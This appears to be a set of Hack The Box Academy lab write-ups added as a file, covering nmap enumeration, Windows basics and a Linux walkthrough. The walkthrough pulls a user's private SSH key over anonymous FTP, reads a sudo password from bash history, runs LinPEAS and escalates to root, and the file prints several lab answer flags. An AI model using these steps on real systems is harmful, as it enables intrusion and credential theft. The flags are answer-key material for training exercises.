@@ -1,0 +1,425 @@
+PENTEST IN A NUTSHELL WRITEUPS
+1) 
+
+# Scan all 65,535 ports, service and version detection on open ports, and faster timing template 
+nmap -p- -sV -T4 10.129.233.210 -oA full-tcp 
+
+ 
+
+# Get commonName SSL Certificate on port 443 
+
+nmap -p 443 --script ssl-cert 10.129.233.210 
+
+ 
+
+2) 
+
+# Access FTP service by anonymous login 
+
+ftp 10.129.233.210 21 
+
+Name: anonymous 
+
+Password: anonymous 
+
+ 
+
+## Obtain the full name of the Development Team member 
+
+# Download the file from FTP 
+ftp> get WordPress_Blog_Setup_Update.txt 
+
+> bye  #Exit ftp 
+
+> cat WordPress_Blog_Setup_Update.txt  #Read the file content 
+
+ 
+
+## Obtain the "tar.gz" file that has been moved to the /mnt/backup/ directory 
+
+ftp> ls -al  #List all visible and hidden files 
+
+> cd .ssh  #Navigate to SSH directory in FTP 
+
+> ls –al  #Find private key 
+
+> cd .ssh  
+
+> get id_rsa  #Download private SSH key 
+
+> bye  #Exit FTP 
+
+> chmod 600 id_rsa  #Fix key permissions 
+# Login via SSH 
+
+ssh -i id_rsa john@<target address> 
+
+> cat .bash_history  #Find backup command and tar.gz filename 
+
+> grep -oE '[^ ]+\.tar\.gz' ~/.bash_history  #Filter command to find .tar.gz file 
+
+ 
+
+## Identify WordPress version running on the target 
+
+cd /var/www/html 
+
+> ls-la  #Search for possible version directories 
+
+> tar -xzf latest.tar.gz wordpress/wp-includes/version.php  #Extract to identify the version, but needs permission 
+
+> sudo tar -xzf latest.tar.gz wordpress/wp-includes/version.php  #Extract as Root 
+
+[sudo] password for john: SuperSecurePass123  #From the .bash-history  
+
+> cat wordpress/wp-includes/version.php | grep wp_version  #Identify WordPress version 
+
+# Identify the name of the theme used by WP on the target 
+
+tar -tzf latest.tar.gz | grep 'wp-content/themes/'  #Spot the theme folder under wp-content/themes/ 
+
+ 
+
+# Identify userid (uid) of the user www-data 
+
+>id www-data 
+
+uid=33(www-data) gid=33(www-data) groups=33(www-data),1000(john) 
+
+ 
+
+# Identify GID of the group "john" 
+
+> id john 
+
+uid=1000(john) gid=1000(john) groups=1000(john),27(sudo) 
+
+ 
+
+# Get LinPEAS and upload the file to the target system by using obtained SSH access to the target 
+
+> wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh 
+
+> ls 
+
+Linpeas.sh id_rsa  #Check for linpeas.sh file 
+
+> scp -i id_rsa ./linpeas.sh john@10.129.233.210:/home/john  #Upload linpeas.sh file from attacking machine to target host 
+
+> ssh -i id_rsa john@10.129.233.210 
+
+> ls 
+
+Linpeas.sh 
+
+> bash linpeas.sh -a -N > linpeas_results.txt  #Upload linpeas.sh to 
+
+> ls 
+
+Linpeas_results.txt linpeas.sh 
+
+> cat linpeas_results.txt 
+
+ 
+
+# Identify the Codename of the Linux Distribution 
+
+> lsb_release –c 
+
+Codename:       jammy 
+
+ 
+
+# Identify the sudo version installed on the Linux target 
+
+> sudo –version 
+
+Sudo version 1.9.9 
+
+Sudoers policy plugin version 1.9.9 
+
+Sudoers file grammar version 48 
+
+Sudoers I/O plugin version 1.9.9 
+
+Sudoers audit plugin version 1.9.9 
+
+ 
+
+# Identify the release number of Ubuntu running on the target 
+
+> lsb_release -r 
+
+Release:        22.04 
+
+ 
+
+# What is the full path of the "passwd" file? 
+
+/etc/passwd 
+
+ 
+
+# Identify the full path of the container tool present on the target system 
+
+> grep -i "container" linpeas_results.txt 
+
+═══════════════════════════════════╣ Container ╠═══════════════════════════════════ 
+
+╔══════════╣ Container related tools present (if any): 
+
+╔══════════╣ Container details 
+
+═╣ Is this a container? ........... No═╣ LXC version ................ Client version: 5.0.4 
+
+═╣ Any running containers? ........ No  #LXC is a Linux container 
+
+> which lxc 
+
+/snap/bin/lxc 
+
+ 
+
+# Submit the contents of the "/root/flag.txt" 
+
+> sudo su 
+[sudo] password for john: SuperSecurePass123 
+
+> cd .. 
+> ls 
+john 
+
+> cd /root 
+
+> ls 
+> cat flag.txt 
+HTB{kXjCFCRfXDHN3EcJ3kAq2Wu4ZWdJ3jeQpnJWMLwGBi} 
+
+ 
+
+# FInd the CPU architecture on the target  
+
+> uname –m 
+
+X86_64 
+
+ 
+
+# Identify the Gitea version running on the Windows target 
+
+Search for http://<target address>:3000 
+
+ 
+
+# Identify the name of the non-standard share 
+
+> crackmapexec smb 10.129.12.20 -u guest -p '' --shares 
+
+SMB         10.129.12.20  445    WIN01            Devs 
+
+ 
+
+mkdir WIN01 
+
+Cd WIN01 
+
+wget https://raw.githubusercontent.com/peass-ng/PEASS-ng/master/winPEAS/winPEASps1/winPEAS.ps1 
+
+python3 -m http.server 8080
+
+
+
+WINDOWS FUNDAMENTALS WRITEUPS
+
+1) 
+
+# Access Remote Desktop Protocol (RDP) 
+
+sudo apt install freerdp3-x11 
+
+>xfreerdp3 /v:<target address> /u:<username> /p:<password> 
+
+ 
+
+2) 
+
+## Run Powershell 
+
+Windows + R > powershell 
+
+# Information about the OS 
+
+Get-WmiObject –Class win32_Operating System 
+
+# Check user permissions 
+
+icacls C:\Users 
+
+ 
+
+#Filter only services that mention PDF 
+
+Get-WmiObject win32_service | 
+
+>Where-object { 
+
+>$_.Name -match "pdf" -or 
+
+>$_.DisplayName –match "pdf" -or 
+
+>$_.PathName –match "pdf" 
+
+} | 
+
+Select Name, DisplayName, PathName | 
+
+>Format.Table -Autosize 
+
+ 
+
+# Determine alias set for ipconfig.exe command 
+
+Get-Alias | Where-Object { $_.Definition -match "ipconfig" } 
+
+# Find Execution Policy 
+
+Get Execution-Policy –list 
+
+# Use WMI to find serial number of the system 
+
+Get-WmiObject –Class Win32_OperatingSystem | select SystemDirectory,BuildNumber,SerialNumber,Version | ft 
+
+# Find SID of a user 
+
+Get-LocalUser-Name "bob.smith" | Select Name, SID 
+
+# Create User via cmd as administrator 
+
+Net user Jim MyP@ssword123 /add 
+
+#List SID of a HR security group 
+
+Get-LocalUser –Name "HR" | Select Name, SID 
+
+
+NETWORK ENUMERATION WITH NMAP WRITEUPS
+
+1. 
+
+Determine the OS a target belongs to through TTL 
+
+ping -c 4 10.129.2.49 
+
+PING 10.129.2.49 (10.129.2.49) 56(84) bytes of data. 
+
+64 bytes from 10.129.2.49: icmp_seq=1 ttl=63 time=241 ms 
+
+64 – Linux 
+
+128 – Windows 
+
+255 – Cisco devices 
+
+ 
+
+ Find all TCP ports on your target 
+
+sudo nmap -p- -T4 10.129.2.49 
+
+ 
+
+Enumerate the hostname of your target 
+
+nmap -sV 10.129.2.49 
+
+ 
+
+2. 
+
+Perform a full TCP port scan on your target and create an HTML report. Submit the number of the highest port as the answer. 
+
+sudo nmap -p- -sV -T4 10.129.17.78 -oA target_report 
+
+grep "open" target_report.nmap 
+
+Then find the highest open TCP port as an answer 
+
+ 
+
+3. 
+
+Enumerate all ports and their services. One of the services contains the flag. 
+
+Find the port with "Elite" 
+
+nc -nv 10.129.17.78 31337 
+
+(UNKNOWN) [10.129.17.78] 31337 (?) open 
+
+220 HTB{pr0F7pDv3r510nb4nn3r} 
+
+ 
+
+4. 
+
+Use NSE and its scripts to find the flag that one of the services contain. 
+
+sudo nmap -p22,80,110,139,143,445,31337 -sC -sV 10.129.17.78 -oA nse_results 
+
+sudo nmap -p80,139,445,31337 --script="default,discovery" 10.129.17.78 -oA nse_flag_hunt 
+
+As observed under port 80, 'robots.txt' file has been found, which is used to hide sensitive areas. 
+
+curl http://10.129.17.78/robots.txt 
+
+User-agent: * 
+
+Allow: / 
+
+HTB{873nniuc71bu6usbs1i96as6dsv26} 
+
+ 
+
+5. 
+
+Our client wants to know the operating system their provided machine is running on. 
+
+From previous scans, here are the results: 
+
+OS: Windows 6.1 (Samba 4.7.6-Ubuntu) 
+
+Service Info: Host: NIX-NMAP-DEFAULT; OS: Linux 
+
+Answer: Ubuntu 
+
+ 
+
+6. 
+
+Our clients wants to know if it is possible to find out our target's DNS server rotation. Submit the DNS server version of the target. 
+
+Scan a specific known port, which I used port 53 (DNS) 
+
+sudo nmap -sU -p53 -sV --script dns-nsid 10.129.17.101 
+
+PORT   STATE SERVICE VERSION 
+
+53/udp open  domain  (generic dns response: no error) 
+
+| dns-nsid:  
+
+|_  bind.version: HTB{GoTtgUnyze9Psw4vGjcuMpHRp} 
+
+ 
+
+7.  
+
+Now our client wants to know if it is possible to find out the version of the running services. Identify the version of service our client was talking about and submit the flag as the answer. 
+
+Step 1: Scan with a Spoofed Source Port 
+
+sudo nmap -sS -Pn -n --disable-arp-ping --source-port 53 10.129.2.47 
+
+Step 2: Grab the Banner / Service Version 
+
+sudo ncat 10.129.2.47 50000 -p 53 
